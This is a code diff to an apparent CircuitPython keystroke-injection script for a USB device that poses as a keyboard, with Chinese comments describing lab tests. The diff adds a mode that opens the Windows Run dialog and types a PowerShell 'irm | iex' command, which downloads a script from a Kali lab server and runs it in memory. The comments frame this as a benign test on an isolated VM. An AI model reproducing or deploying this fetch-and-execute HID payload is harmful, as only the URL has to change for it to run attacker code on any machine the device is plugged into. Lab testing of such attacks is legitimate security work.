@@ -35,8 +35,13 @@ layout = KeyboardLayoutUS(kbd)
 
 # 測試模式切換：
 # - "notepad_benchmark" : 於焦點視窗（記事本）輸出無害時序測試字串
-# - "cmd_benign"        : 僅限於隔離 Win10 VM (Medical_Lab_Net) 模擬開啟 cmd 並執行無害唯讀指令
+# - "cmd_benign"        : 模擬開啟 cmd 並執行無害唯讀指令（echo / whoami）
+# - "fileless_benign"   : 情境 A — 僅限隔離 Win10 VM (Medical_Lab_Net) 模擬
+#                         從 Kali 實驗伺服器無檔案載入無害警示視窗腳本
 TEST_MODE = "cmd_benign"
+
+# 情境 A 隔離實驗室 Kali Linux HTTP 伺服器位址（切勿指向公網或真實系統）
+KALI_LAB_URL = "http://192.168.56.20:8000/benign_alert.ps1"
 
 # 無害時序採集測試字串（包含大小寫與常見符號，可觀察繁中 IME 干擾與時序分佈）
 BENIGN_TEST_STRING = """
@@ -87,6 +92,18 @@ def run_cmd_benign_demo(flight_s: float = 0.012) -> None:
     type_with_profile("whoami", flight_s=flight_s)
 
 
+def run_fileless_benign_demo(url: str, flight_s: float = 0.012) -> None:
+    """
+    情境 A（僅限隔離實驗室 Medical_Lab_Net）：
+    模擬透過 Win+R 啟動 PowerShell 從隔離 Kali 伺服器載入「無害視覺化警示視窗腳本」至記憶體執行。
+    安全邊界：目標腳本僅顯示 MessageBox，無任何後門、外連或系統變更。
+    """
+    kbd.send(Keycode.GUI, Keycode.R)
+    time.sleep(0.6)
+    cmd = f'powershell -NoProfile -Command "irm {url} | iex"'
+    type_with_profile(cmd, flight_s=flight_s)
+
+
 if arm_pin.value:
     # GP15 未接地：安全待命模式
     print("[SAFE MODE] GP15 未接地，不執行 HID 鍵盤輸出。可安全編輯 CIRCUITPY 檔案。")
@@ -99,6 +116,8 @@ else:
     led.value = True
     if TEST_MODE == "cmd_benign":
         run_cmd_benign_demo(flight_s=0.012)
+    elif TEST_MODE == "fileless_benign":
+        run_fileless_benign_demo(KALI_LAB_URL, flight_s=0.012)
     else:
         type_with_profile(BENIGN_TEST_STRING, dwell_s=0.008, flight_s=0.012)
     led.value = False
